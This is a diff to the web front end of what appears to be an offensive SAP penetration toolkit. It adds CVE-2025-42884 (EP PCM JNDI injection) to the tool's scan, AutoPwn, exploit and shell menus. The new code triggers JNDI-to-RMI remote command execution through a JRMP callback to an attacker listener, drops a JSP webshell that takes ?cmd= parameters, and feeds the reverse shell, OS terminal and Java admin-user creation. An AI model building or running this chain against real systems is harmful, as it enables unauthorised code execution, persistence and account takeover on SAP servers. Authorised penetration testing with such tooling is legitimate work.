@@ -1105,6 +1105,7 @@ body {
       <div class="dd-item" onclick="checkAllGateways()">&#128272; Check All GW Vulnerabilities</div>
       <div class="dd-item" onclick="checkAllBetrusted()">&#128272; Check All 10KBlaze (MS Betrusted)</div>
       <div class="dd-item" onclick="checkAllCve31324()">&#128272; Check All CVE-2025-31324 (Java VisualComposer)</div>
+      <div class="dd-item" onclick="checkAllCve42884()">&#128272; Check All CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
       <div class="dd-item" onclick="checkAllCve6287()">&#128272; Check All CVE-2020-6287 (RECON)</div>
       <div class="dd-item" onclick="checkAllCve22536()">&#128272; Check All CVE-2022-22536 (ICMAD)</div>
       <div class="dd-item" onclick="checkAllCve58240()">&#128272; Check All CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
@@ -1439,6 +1440,7 @@ body {
       <div class="ctx-item" data-action="check_ms">&#128270; Check MS Betrusted &mdash; 10KBlaze (CVE-2020-6207)</div>
       <div class="ctx-item" data-action="check_cve_58240">&#128270; Check CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
       <div class="ctx-item" data-action="check_cve_31324">&#128270; Check CVE-2025-31324 (Java VisualComposer)</div>
+      <div class="ctx-item" data-action="check_cve_42884" title="NON-DESTRUCTIVE.  Probes the Enterprise Portal PCM admin SOAP web service (DefaultService_PcmSi) on the AS Java HTTP port: fetches the binding WSDL (unauth check) and runs a JNDI timing oracle (does an attacker-set java.naming.provider.url make the node dial an outbound socket from new InitialContext(env)?).  Sends only benign SOAP calls + loopback latency probes — no serialized object.  Verdict JNDI_INJECTION_LIVE = unauth + unpatched for Note 3660969.  Java-only.">&#128270; Check CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
       <div class="ctx-item" data-action="check_cve_6287">&#128270; Check CVE-2020-6287 (RECON)</div>
       <div class="ctx-item" data-action="check_cve_22536">&#128270; Check CVE-2022-22536 (ICMAD smuggle)</div>
       <div class="ctx-item" data-action="wd_rediscover">&#128260; Rediscover WD topology (cache + backends)</div>
@@ -1473,6 +1475,7 @@ body {
       <div class="ctx-item" data-action="exploit_cve_58240_unregister">&#128245; Unregister Rogue ASCS Gateway (cleanup)</div>
       <div class="ctx-item" data-action="create_user_java">&#128100; Create User (Java UME)</div>
       <div class="ctx-item" data-action="exploit_cve_31324_drop">&#128272; Drop JSP Webshell (CVE-2025-31324)</div>
+      <div class="ctx-item" data-action="exploit_cve_42884_drop" title="Drop a JSP webshell via one CVE-2025-42884 blind fire.  Writes the tiny (838 B) JSP to the derived irj/root with a single PowerShell -EncodedCommand WriteAllBytes, then verifies it over HTTP.  Afterwards the OS Command Terminal, File Browser and Create-User (Java UME) all work with CAPTURED output through that webshell.  Windows targets only (the single-shot write is Windows-specific).  Remember to remove the file when done.">&#128272; Drop JSP Webshell (CVE-2025-42884)</div>
       <div class="ctx-item" data-action="wd_admin_probe_defaults">&#128270; Probe WD admin default credentials</div>
       <div class="ctx-item" data-action="icmad_acl_bypass">&#9889; ICMAD ACL Bypass Sweep (CVE-2022-22536)</div>
       <div class="ctx-item" data-action="icmad_heapdump_pull">&#128190; ICMAD &#8594; Pull Heap Dump (HPROF)</div>
@@ -1661,6 +1664,7 @@ body {
   <div class="ctx-item" id="map-ctx-check-all-gw" data-action="map_check_all_gw">&#128272; Check All GW Vulnerabilities</div>
   <div class="ctx-item" id="map-ctx-check-all-betrusted" data-action="map_check_all_betrusted">&#128272; Check All 10KBlaze (MS Betrusted)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-31324" data-action="map_check_all_cve_31324">&#128272; Check All CVE-2025-31324 (Java VisualComposer)</div>
+  <div class="ctx-item" id="map-ctx-check-all-cve-42884" data-action="map_check_all_cve_42884">&#128272; Check All CVE-2025-42884 (Java EP PCM JNDI inj.)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-6287" data-action="map_check_all_cve_6287">&#128272; Check All CVE-2020-6287 (RECON)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-22536" data-action="map_check_all_cve_22536">&#128272; Check All CVE-2022-22536 (ICMAD)</div>
   <div class="ctx-item" id="map-ctx-check-all-cve-58240" data-action="map_check_all_cve_58240">&#128272; Check All CVE-2026-58240 (MS ASCS_GW rogue reg.)</div>
@@ -3279,6 +3283,7 @@ body {
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-gw" checked> Gateway SAPXPG</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-10k"> 10KBlaze (MS betrusted, SAP Note 2890213) — slow, off by default</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-31324" checked> CVE-2025-31324 (VisualComposer RCE)</label>
+    <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-42884" checked> CVE-2025-42884 (EP PCM JNDI inj., Note 3660969)</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-scan-recon" checked> CVE-2020-6287 (RECON)</label>
     <label class="autopwn-cb"><input type="checkbox" id="apwn-dpmon-sapstar" checked> dpmon virtual SAP* (kernel &ge; 790, ABAP only)</label>
 
@@ -4601,7 +4606,7 @@ function _isBareAwsDefaultNode(n) {
     || (n.created_users || []).length
     || (n.findings || []).length
     || n.gw_vulnerable || n.ms_vulnerable
-    || n.cve_2025_31324_vulnerable || n.cve_2020_6287_vulnerable
+    || n.cve_2025_31324_vulnerable || n.cve_2025_42884_vulnerable || n.cve_2020_6287_vulnerable
     || n.cve_2022_22536_vulnerable
     || anyRealPort
     || n.locked);   // issue #85: a locked placeholder stays visible
@@ -5765,7 +5770,7 @@ function updateMap() {
     if (n.is_production) fill = '#4a1a1a';
     else if (Object.keys(n.clients || {}).length > 0) fill = '#4a3a1a';
 
-    if (n.pwned || n.has_critical_finding || n.gw_vulnerable || n.ms_vulnerable || n.cve_2025_31324_vulnerable || n.cve_2020_6287_vulnerable || n.cve_2022_22536_vulnerable) { borderColor = '#8b0000'; borderWidth = 6; }
+    if (n.pwned || n.has_critical_finding || n.gw_vulnerable || n.ms_vulnerable || n.cve_2025_31324_vulnerable || n.cve_2025_42884_vulnerable || n.cve_2020_6287_vulnerable || n.cve_2022_22536_vulnerable) { borderColor = '#8b0000'; borderWidth = 6; }
     // Password-spray hit without SAP_ALL (issue #69, PR5-de-gate).
     // The authority probe tiers each hit: sap_all upgrades
     // node.pwned=True above (red), privileged shows orange rim,
@@ -6067,6 +6072,7 @@ function updateMap() {
     if (n.gw_vulnerable) vulnList.push('Gateway SAPXPG (unauth RCE)');
     if (n.ms_vulnerable) vulnList.push('MS betrusted (CVE-2020-6207)');
     if (isJava && n.cve_2025_31324_vulnerable) vulnList.push('CVE-2025-31324 (Java VisualComposer)');
+    if (isJava && n.cve_2025_42884_vulnerable) vulnList.push('CVE-2025-42884 (Java EP PCM JNDI inj.)');
     if (isJava && n.cve_2020_6287_vulnerable) vulnList.push('CVE-2020-6287 (RECON)');
     if (n.cve_2022_22536_vulnerable) vulnList.push('CVE-2022-22536 (ICMAD)');
     const vulnCount = vulnList.length;
@@ -7213,6 +7219,7 @@ function getSuggestedActions(n, sid) {
   const hasGw = !!n.gw_vulnerable;
   const hasMs = !!n.ms_vulnerable;
   const hasCve31324 = !!n.cve_2025_31324_vulnerable;
+  const hasCve42884 = !!n.cve_2025_42884_vulnerable;
   const hasCve6287 = !!n.cve_2020_6287_vulnerable;
   const pwned = !!n.pwned;
   const creds = n.credentials || [];
@@ -7240,7 +7247,7 @@ function getSuggestedActions(n, sid) {
   });
   const linuxLpeViable = !isWin && (n.copyfail_vulnerable || n.dirtyfrag_vulnerable || n.peditcow_vulnerable);
   const winLpeViable = isWin && (n.miniplasma_vulnerable || n.godpotato_vulnerable || n.efspotato_vulnerable);
-  const hasOsExec = hasGw || hasCve31324 || created.length > 0;
+  const hasOsExec = hasGw || hasCve31324 || hasCve42884 || created.length > 0;
 
   // Phase 1: Discovery — has system info but no vuln checks done
   const stackKnown = isAbap || isJava;
@@ -7264,7 +7271,9 @@ function getSuggestedActions(n, sid) {
     suggestions.push({icon: '⚡', label: 'Betrusted Chain', action: 'create_user_betrusted'});
   if (hasCve31324 && !pwned)
     suggestions.push({icon: '⚡', label: 'Exploit CVE-2025-31324', action: 'exploit_cve_31324_drop'});
-  if (isJava && (hasCve31324 || hasCve6287 || hasGw) && !hasJavaUmeUser)
+  if (hasCve42884 && !pwned)
+    suggestions.push({icon: '⚡', label: 'Exploit CVE-2025-42884 (RCE)', action: 'exploit_cve_42884_rce'});
+  if (isJava && (hasCve31324 || hasCve42884 || hasCve6287 || hasGw) && !hasJavaUmeUser)
     suggestions.push({icon: '👤', label: 'Create User (Java UME)', action: 'create_user_java'});
   if ((hasVerified || created.length > 0) && !pwned && isAbap)
     suggestions.push({icon: '🔓', label: 'Privilege Escalation', action: 'lpe'});
@@ -7453,6 +7462,9 @@ function showCtxMenu(e, sid) {
   const isWebDispatcher = sysType === 'WEB_DISPATCHER';
   const isWindows = n && (n.os_type || '').toLowerCase().includes('windows');
   const hasCve31324 = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884 = n && n.cve_2025_42884_vulnerable;
+  const hasCve42884Shell = n && (n.cve_2025_31324_shells || []).some(
+    s => s && (s.method === 'cve_42884_write'));
   const hasSshAccess = n && (n.ssh_access || []).length > 0;
   // SAPControl OSExecute pivot — any INCOMING Type-G connection from
   // another node whose credentials we've verified against SAPControl
@@ -7539,6 +7551,7 @@ function showCtxMenu(e, sid) {
     // host runs ABAP/Java alongside the WD).
     'check_ms':         isAbapStack || isJavaStack,
     'check_cve_31324':       isJavaStack,             // Java-only vulnerability
+    'check_cve_42884':       isJavaStack,             // Java-only (EP PCM admin WS)
     'check_cve_58240':       isAbapStack,             // MS ASCS_GW rogue reg. (ABAP/dual-stack MS)
     'exploit_cve_58240_register':   hasCve58240Check,      // need check to have flagged opcodes present
     'exploit_cve_58240_unregister': hasCve58240Registered, // only after we've actually registered
@@ -7549,11 +7562,12 @@ function showCtxMenu(e, sid) {
     'wd_admin_probe_defaults': isWebDispatcher,
     'wd_extract_icmauth':    isWebDispatcher,
     'exploit_cve_31324_drop': hasCve31324,            // need confirmed CVE-2025-31324
+    'exploit_cve_42884_drop': hasCve42884,            // Java EP PCM JNDI → webshell drop
     'icmad_acl_bypass':      !!n.cve_2022_22536_port, // need confirmed ICMAD port (live or patch-table)
     'icmad_heapdump_pull':   !!(n.cve_2022_22536_acl_bypass
                                   && n.cve_2022_22536_acl_bypass['/heapdump/']
                                   && n.cve_2022_22536_acl_bypass['/heapdump/'].via === 'smuggle'),
-    'create_user_java':      isJavaStack && (hasCve31324 || hasCve6287 || hasGwVuln),
+    'create_user_java':      isJavaStack && (hasCve31324 || hasCve42884 || hasCve6287 || hasGwVuln),
     // Betrusted needs a plaintext MS.  If the port speaks TLS
     // (msSecureComms), the attack path is closed regardless of the
     // rest — hide the menu item.
@@ -7720,9 +7734,9 @@ function showCtxMenu(e, sid) {
     //     user — if the manual cred is lower-priv, SXPG will fail cleanly
     //     with an authority error.
     //   - CVE-2025-31324 webshell: Java only, unauth.
-    'os_terminal':      hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
-    'file_browser':     hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
-    'reverse_shell':    hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasSshAccess || hasSapControlOsExec,
+    'os_terminal':      hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884 || hasSshAccess || hasSapControlOsExec,
+    'file_browser':     hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884Shell || hasSshAccess || hasSapControlOsExec,
+    'reverse_shell':    hasGwVuln || (isAbapStack && hasUsableAbapAccess) || hasCve31324 || hasCve42884 || hasSshAccess || hasSapControlOsExec,
     'ssh_harvest':      !isWindows && (hasGwVuln || hasCve31324 || hasCreatedUsers),
     'ssh_harvest_root': !isWindows && (hasGwVuln || hasCve31324 || hasCreatedUsers)
                           && !!(n && (n.copyfail_root_obtained || n.dirtyfrag_root_obtained
@@ -7868,6 +7882,7 @@ function showCtxMenu(e, sid) {
         ? 'MS port requires TLS/SystemPKI and no vulnerable RFC Gateway is available.  Neither betrusted nor GW SAPXPG can be used to create a user on this target.'
         : 'Requires a vulnerable MS (betrusted) or gateway'),
     'check_cve_31324':       'Only applicable to Java / double-stack systems',
+    'check_cve_42884':       'Only applicable to Java / double-stack systems (Enterprise Portal PCM admin WS)',
     'check_cve_58240':       'Only applicable to ABAP / double-stack systems (MS is an ABAP kernel component)',
     'exploit_cve_58240_register':   'Run "Check CVE-2026-58240" first — need a target where the opcode family is recognised',
     'exploit_cve_58240_unregister': 'Nothing to clean up — no rogue ASCS gateway has been registered from this session',
@@ -7882,9 +7897,10 @@ function showCtxMenu(e, sid) {
         ? 'Harvest BTP Credentials is ABAP-only — the backend reads OA2C_CLIENT[_EXT] (OAuth profiles) and RSECTAB via RFC, both ABAP DDIC tables.  Java SecStore has no native BTP OAuth client equivalent.'
         : 'Needs a verified RFC credential or a SAPMAP-created user — RFC_READ_TABLE on OA2C / RSECTAB needs a working ABAP logon.  Run Standard Scan + Provide Credentials, or create a user via the GW / 10KBLAZE / dpmon chains first.'),
     'exploit_cve_31324_drop': 'Run Check CVE-2025-31324 first; vulnerability required',
+    'exploit_cve_42884_drop': 'Run Check CVE-2025-42884 first; Java EP PCM JNDI vulnerability required (webshell drop is Windows-only)',
     'icmad_acl_bypass':       'Run Check CVE-2022-22536 first to discover a vulnerable ICM port',
     'icmad_heapdump_pull':    'Run ICMAD ACL Bypass Sweep first; /heapdump/ must bypass to enable HPROF pull',
-    'create_user_java':      'Requires Java / dual-stack system AND a usable CVE-2025-31324, RECON, or GW SAPXPG vuln',
+    'create_user_java':      'Requires Java / dual-stack system AND a usable CVE-2025-31324, CVE-2025-42884, RECON, or GW SAPXPG vuln',
     'create_user_gw':   'Requires a vulnerable RFC Gateway',
     'import_transport': (hasSshAccess
         ? 'Not available on SSH-only pwned hosts — transport import requires direct ABAP/RFC access.'
@@ -8011,9 +8027,9 @@ function showCtxMenu(e, sid) {
     'impact_assess_java': (javaDeployBlocked
         ? 'RECON admin user exists but no JSP-deploy primitive is reachable (CTC ConfigServlet removed, admin telnet firewalled). System is hardened — data extraction not available from here.'
         : 'Requires Java/dual-stack + CVE-2025-31324, GW SAPXPG, or a Java admin user with a reachable CTC / telnet endpoint'),
-    'os_terminal':      'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), CVE-2025-31324 webshell (Java), SSH lateral movement, or SAPControl OSExecute from a verified Type-G destination',
-    'file_browser':     'Requires an OS-exec path: vulnerable GW, ABAP verified/created user, CVE-2025-31324 webshell, SSH lateral, or SAPControl OSExecute',
-    'reverse_shell':    'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), or CVE-2025-31324 webshell (Java)',
+    'os_terminal':      'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), CVE-2025-31324 / CVE-2025-42884 (Java), SSH lateral movement, or SAPControl OSExecute from a verified Type-G destination',
+    'file_browser':     'Requires an OS-exec path: vulnerable GW, ABAP verified/created user, CVE-2025-31324 or a dropped CVE-2025-42884 webshell, SSH lateral, or SAPControl OSExecute',
+    'reverse_shell':    'Requires an OS-exec path: vulnerable GW (any stack), ABAP verified/created user (SXPG), or CVE-2025-31324 / CVE-2025-42884 (Java)',
     'ssh_harvest':      'Requires OS-exec on a Linux host — reads /etc/passwd + .ssh dirs via GW SAPXPG, CVE-2025-31324, or SXPG_STEP_XPG_START',
     'ssh_harvest_root': 'Requires a viable Linux LPE (Copy Fail / pedit-COW / Dirty Frag) — run "Escalate to Root" first. Reads ALL users\' .ssh directories as root.',
     'ssh_test_keys':    'Test previously harvested SSH keys against all map nodes — run SSH Harvest first',
@@ -8199,7 +8215,9 @@ function showCtxMenu(e, sid) {
     'read_java_destinations':     !isJavaStack && !hasSapControlOsExec,
     'check_cve_6287':             !isJavaStack,
     'check_cve_31324':            !isJavaStack,
+    'check_cve_42884':            !isJavaStack,
     'exploit_cve_31324_drop':     !isJavaStack,
+    'exploit_cve_42884_drop':     !isJavaStack,
     // CVE-2026-58240 register/unregister: hide them entirely until
     // the check has fired on this node.  Prevents operators from
     // clicking a destructive write on an unchecked node — and de-
@@ -9868,6 +9886,8 @@ async function ctxAction(action) {
       await api('POST', `node/${sid}/check_ms`); break;
     case 'check_cve_31324':
       await api('POST', `node/${sid}/check_cve_2025_31324`); break;
+    case 'check_cve_42884':
+      await api('POST', `node/${sid}/check_cve_2025_42884`); break;
     case 'check_cve_58240':
       await api('POST', `node/${sid}/check_cve_2026_58240`); break;
     case 'exploit_cve_58240_register': {
@@ -9920,6 +9940,7 @@ async function ctxAction(action) {
       if (isA || isJ) jobs.push(api('POST', `node/${sid}/check_ms`));
       if (isA) jobs.push(api('POST', `node/${sid}/check_cve_2026_58240`));
       if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2025_31324`));
+      if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2025_42884`));
       if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2020_6287`));
       if (isA || isJ || nn.is_web_dispatcher) jobs.push(api('POST', `node/${sid}/check_cve_2022_22536`));
       await Promise.allSettled(jobs);
@@ -10123,20 +10144,27 @@ async function ctxAction(action) {
       const g = prompt('Add to group (blank = Administrators):', 'Administrators');
       const n = (mapState.nodes || {})[sid];
       const hasCve = n && n.cve_2025_31324_vulnerable;
+      const hasCve42884b = n && n.cve_2025_42884_vulnerable;
       const hasRecon = n && n.cve_2020_6287_vulnerable;
       const hasGw  = n && n.gw_vulnerable;
       let method = 'auto';
       const paths = [];
-      if (hasCve)   paths.push('"cve" (CVE-2025-31324)');
-      if (hasRecon) paths.push('"recon" (CVE-2020-6287 RECON)');
-      if (hasGw)    paths.push('"gw" (RFC Gateway SAPXPG)');
+      if (hasCve)       paths.push('"cve" (CVE-2025-31324)');
+      if (hasCve42884b) paths.push('"42884" (CVE-2025-42884 EP PCM JNDI)');
+      if (hasRecon)     paths.push('"recon" (CVE-2020-6287 RECON)');
+      if (hasGw)        paths.push('"gw" (RFC Gateway SAPXPG)');
       if (paths.length > 1) {
         const m = prompt('Method — ' + paths.join(', ') +
                           '.\nLeave "auto" to let SAPMAP pick the best:', 'auto');
         if (m === null) break;
-        if (/^cve/i.test(m) && !/recon/i.test(m)) method = 'cve_31324';
+        if (/42884/.test(m)) method = 'cve_42884';
+        else if (/^cve/i.test(m) && !/recon/i.test(m)) method = 'cve_31324';
         else if (/^recon/i.test(m)) method = 'recon';
         else if (/^gw/i.test(m)) method = 'gw';
+      } else if (paths.length === 1 && hasCve42884b && !hasCve && !hasRecon && !hasGw) {
+        // 42884 is the only Java-user path available — pick it explicitly
+        // (auto does not include 42884).
+        method = 'cve_42884';
       }
       await api('POST', `node/${sid}/create_user_java`, {
         username: u.trim(),
@@ -10160,6 +10188,71 @@ async function ctxAction(action) {
               'Or use the OS Command Terminal with method ' +
               '"CVE-2025-31324 (Java unauth)" for an interactive console with ' +
               'captured stdout.');
+      } else {
+        alert('Drop failed: ' + ((r && r.error) || 'unknown error'));
+      }
+      break;
+    }
+    case 'exploit_cve_42884_rce': {
+      const n = (mapState.nodes || {})[sid];
+      if (!n || !n.cve_2025_42884_vulnerable) {
+        alert('CVE-2025-42884 is not confirmed on this node — run ' +
+              '"Check CVE-2025-42884" first.');
+        break;
+      }
+      const hasShell = n && (n.cve_2025_31324_shells || []).length > 0;
+      const cmd = prompt(
+        'Exploit CVE-2025-42884 — Run OS Command (JNDI→RMI RCE)\n\n' +
+        'Runs as <sid>adm via a one-shot JRMP gadget delivery.\n' +
+        (hasShell
+          ? 'A webshell is dropped — output will be captured.\n\n'
+          : 'No webshell dropped yet — this is a BLIND fire (no stdout). ' +
+            'Use "Drop JSP Webshell (CVE-2025-42884)" first for captured ' +
+            'output.\n\n') +
+        'OS command (Windows: a plain command like "whoami" is fine):',
+        'whoami');
+      if (cmd === null || !cmd.trim()) break;
+      const lh = prompt(
+        'Attacker JRMP listener host — the IP the TARGET dials back to ' +
+        '(must be reachable FROM the target).\n\nLeave blank to auto-detect / ' +
+        'use the node’s 10KBLAZE Attacker IP override:', localIp || '');
+      if (lh === null) break;
+      const lp = prompt('JRMP listener port:', '1099');
+      if (lp === null) break;
+      const r = await api('POST', `node/${sid}/exploit_cve_2025_42884`, {
+        mode: 'command',
+        command: cmd.trim(),
+        listener_host: (lh || '').trim(),
+        listener_port: parseInt(lp, 10) || 1099,
+      });
+      if (r && r.success) {
+        const out = (r.output || []).join('\n');
+        alert('CVE-2025-42884 RCE fired.\n' +
+              (r.gadget_sent ? 'Gadget DELIVERED (target dialed back: ' +
+                 (r.connect_backs || []).join(', ') + ').\n' : '') +
+              (out ? '\nOutput:\n' + out : '\n' + (r.note || '')));
+      } else {
+        alert('RCE failed: ' + ((r && (r.error || r.note)) ||
+              'unknown error'));
+      }
+      break;
+    }
+    case 'exploit_cve_42884_drop': {
+      if (!confirm('Drop a JSP webshell via CVE-2025-42884?\n\n' +
+                    'One blind JNDI→RMI fire writes a tiny JSP under ' +
+                    '/irj/<name>.jsp (Windows target), then verifies it. ' +
+                    'Afterwards the OS Terminal / File Browser / Create-User ' +
+                    'get captured output.  Remember to remove the file when ' +
+                    'done.')) break;
+      const r = await api('POST', `node/${sid}/exploit_cve_2025_42884`,
+                          { mode: 'dropshell' });
+      if (r && r.success) {
+        alert('Shell dropped at:\n' + r.shell_url +
+              '\n\nDirect URL example — append ?cmd=<command>:\n' +
+              r.shell_url + '?cmd=whoami\n\n' +
+              'Or use the OS Command Terminal with method ' +
+              '"CVE-2025-42884 (Java EP PCM JNDI)" for an interactive console ' +
+              'with captured stdout.');
       } else {
         alert('Drop failed: ' + ((r && r.error) || 'unknown error'));
       }
@@ -12337,6 +12430,14 @@ function showDetails(sid, opts) {
       }${(n.cve_2025_31324_shells || []).length
           ? ` · <span style="color:#f0883e">${(n.cve_2025_31324_shells || []).length} JSP shell(s) dropped</span>`
           : ''}</span></div>` : ''}
+      ${(n.system_type || '').toUpperCase().indexOf('JAVA') !== -1 ? `
+      <div class="detail-row"><span class="detail-key">CVE-2025-42884</span><span class="detail-val">${
+        n.cve_2025_42884_vulnerable
+          ? `<span style="color:#f85149">YES — EP PCM JNDI injection, unauth (port ${n.cve_2025_42884_port})</span><span style="color:#8b949e"> · env consumed, unpatched for Note 3660969</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('exploit_cve_42884_rce')">Exploit →</span>` : '')
+          : n.cve_2025_42884_checked
+            ? `<span style="color:#3fb950">Not live</span><span style="color:#8b949e"> · ${escHtml(n.cve_2025_42884_verdict || '')}${n.cve_2025_42884_evidence ? ' · ' + escHtml(n.cve_2025_42884_evidence) : ''}</span>`
+            : 'Not checked'
+      }</span></div>` : ''}
       ${(n.system_type || '').toUpperCase().indexOf('JAVA') !== -1 ? `
       <div class="detail-row"><span class="detail-key">CVE-2020-6287</span><span class="detail-val">${
         n.cve_2020_6287_vulnerable
@@ -18480,6 +18581,7 @@ function showTerminalModal(sid) {
   const hasVerifiedCredT = !!(n && (n.credentials || []).some(c => c && c.verified));
   const hasAbapUser = hasCreated || hasVerifiedCredT;
   const hasCve = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884 = n && n.cve_2025_42884_vulnerable;
   const hasCveShell = n && (n.cve_2025_31324_shells || []).length > 0;
   const sysTypeT = (n && n.system_type || '').toUpperCase();
   const isAbapT = sysTypeT.indexOf('ABAP') !== -1;
@@ -18498,6 +18600,7 @@ function showTerminalModal(sid) {
   addT('gateway', 'Gateway (unauthenticated)', !hasGw);
   if (isAbapT) addT('sxpg', 'SXPG (via any SAP user)', !hasAbapUser);
   addT('cve_31324', 'CVE-2025-31324 (Java unauth)', !hasCve);
+  addT('cve_42884', 'CVE-2025-42884 (Java EP PCM JNDI)', !hasCve42884);
   // SAPControl OSExecute — enabled when there's an incoming Type-G
   // destination with os_exec_verified=True.  Shell as <sid>adm via
   // the SAPControl SOAP endpoint.
@@ -18546,8 +18649,9 @@ function showTerminalModal(sid) {
                               : (hasCve ? 'cve_31324'
                                         : (hasGw ? 'gateway'
                                                  : (isAbapT && hasAbapUser ? 'sxpg'
-                                                   : (_scConn ? 'sapcontrol'
-                                                     : (hasSsh ? 'ssh' : 'gateway')))));
+                                                   : (hasCve42884 ? 'cve_42884'
+                                                     : (_scConn ? 'sapcontrol'
+                                                       : (hasSsh ? 'ssh' : 'gateway'))))));
   // Info text
   let info = [];
   if (hasGw) info.push('Gateway: vulnerable');
@@ -18556,6 +18660,13 @@ function showTerminalModal(sid) {
     info.push(hasCveShell
       ? 'CVE-2025-31324: vulnerable (shell dropped — output captured)'
       : 'CVE-2025-31324: vulnerable (no shell — run "Drop JSP Webshell" for output)');
+  }
+  if (hasCve42884) {
+    const has42884Shell = (n.cve_2025_31324_shells || []).some(
+      s => s && s.method === 'cve_42884_write');
+    info.push(has42884Shell
+      ? 'CVE-2025-42884: vulnerable (webshell dropped — output captured)'
+      : 'CVE-2025-42884: vulnerable (blind — first command auto-drops a webshell on Windows for output)');
   }
   if (hasWinLpe) {
     const technique = n.efspotato_vulnerable ? 'EfsPotato'
@@ -19925,6 +20036,7 @@ async function showShellModal(sid) {
   const hasVerifiedCredS = !!(n && (n.credentials || []).some(c => c && c.verified));
   const hasAbapUserS = hasCreated || hasVerifiedCredS;
   const hasCve = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884S = n && n.cve_2025_42884_vulnerable;
   const sysTypeS = (n && n.system_type || '').toUpperCase();
   const isAbapS = sysTypeS.indexOf('ABAP') !== -1;
   const methodSel = document.getElementById('shell-method');
@@ -19941,6 +20053,7 @@ async function showShellModal(sid) {
   addS('gateway', 'Gateway (unauthenticated)', !hasGw);
   if (isAbapS) addS('sxpg', 'SXPG (via any SAP user)', !hasAbapUserS);
   addS('cve_31324', 'CVE-2025-31324 (Java unauth)', !hasCve);
+  addS('cve_42884', 'CVE-2025-42884 (Java EP PCM JNDI)', !hasCve42884S);
   // SYSTEM via Windows LPE — only meaningful for Windows targets +
   // a viable Windows LPE technique was reported by Check Windows LPE.
   const hasWinLpeS = n && (n.efspotato_vulnerable
@@ -19971,12 +20084,14 @@ async function showShellModal(sid) {
                                : (hasCve ? 'cve_31324'
                                          : (hasGw ? 'gateway'
                                                   : (isAbapS && hasAbapUserS ? 'sxpg'
-                                                    : (hasSshS ? 'ssh' : 'gateway'))));
+                                                    : (hasCve42884S ? 'cve_42884'
+                                                      : (hasSshS ? 'ssh' : 'gateway')))));
 
   let info = [];
   if (hasGw) info.push('Gateway: vulnerable');
   if (hasAbapUserS && isAbapS) info.push('SXPG: user available');
   if (hasCve) info.push('CVE-2025-31324: vulnerable');
+  if (hasCve42884S) info.push('CVE-2025-42884: vulnerable (JNDI→RMI)');
   if (hasWinLpeS) {
     const techS = n.efspotato_vulnerable ? 'EfsPotato'
                    : n.godpotato_vulnerable ? 'GodPotato'
@@ -20295,6 +20410,18 @@ async function checkAllCve31324() {
   }
   if (confirm(`Check CVE-2025-31324 (VisualComposer JSP unauth) on ${eligible.length} Java system(s)?`))
     await api('POST', 'actions/check_all_cve_31324');
+  startPolling();
+}
+async function checkAllCve42884() {
+  const nodes = Object.values(mapState.nodes || {});
+  const eligible = nodes.filter(n =>
+    ((n.system_type || '').toUpperCase().indexOf('JAVA') !== -1));
+  if (eligible.length < 1) {
+    alert('No Java / double-stack systems on the map - CVE-2025-42884 only affects AS Java Enterprise Portal (PCM admin WS).');
+    return;
+  }
+  if (confirm(`Check CVE-2025-42884 (EP PCM JNDI injection, unauth) on ${eligible.length} Java system(s)?  Non-destructive: WSDL + timing oracle only.`))
+    await api('POST', 'actions/check_all_cve_42884');
   startPolling();
 }
 async function checkAllCve6287() {
@@ -20683,6 +20810,7 @@ async function launchAutoPwn() {
     scan_gw:     document.getElementById('apwn-scan-gw').checked,
     scan_10kblaze: document.getElementById('apwn-scan-10k').checked,
     scan_cve_31324: document.getElementById('apwn-scan-31324').checked,
+    scan_cve_42884: document.getElementById('apwn-scan-42884').checked,
     scan_recon:  document.getElementById('apwn-scan-recon').checked,
     try_dpmon_sap_star: document.getElementById('apwn-dpmon-sapstar').checked,
     include_lpe: document.getElementById('apwn-lpe').checked,
@@ -23870,6 +23998,7 @@ document.getElementById('map-ctx-menu').addEventListener('click', function(e) {
     case 'map_check_all_gw': checkAllGateways(); break;
     case 'map_check_all_betrusted': checkAllBetrusted(); break;
     case 'map_check_all_cve_31324': checkAllCve31324(); break;
+    case 'map_check_all_cve_42884': checkAllCve42884(); break;
     case 'map_check_all_cve_6287': checkAllCve6287(); break;
     case 'map_check_all_cve_22536': checkAllCve22536(); break;
     case 'map_check_all_cve_58240': checkAllCve58240(); break;
